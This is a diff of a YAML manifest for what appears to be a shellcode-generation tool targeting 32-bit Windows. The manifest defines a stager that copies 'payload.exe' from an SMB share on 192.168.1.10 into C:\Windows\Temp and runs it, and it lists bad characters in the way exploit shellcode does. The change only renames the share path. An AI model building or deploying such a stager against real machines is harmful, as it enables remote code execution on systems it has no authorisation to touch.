@@ -3,7 +3,7 @@ template: ir_move_then_run
 #
 # Build:
 #   uv run emitrion emitrion/manifests/win-x86/ir_move_then_run.yaml \
-#       --src "\\\\192.168.1.10\\kalismb\\payload.exe" \
+#       --src "\\\\192.168.1.10\\share\\payload.exe" \
 #       --dst "C:\\Windows\\Temp\\payload.exe" \
 #       --out emitter_out/
 badchars: ["00", "0a", "0d"]
@@ -15,7 +15,7 @@ functions:
 
 strings:
   - label: src_path
-    value: "\\\\192.168.1.10\\kalismb\\payload.exe"
+    value: "\\\\192.168.1.10\\share\\payload.exe"
     method: mov
     dest: edi
   - label: dst_path
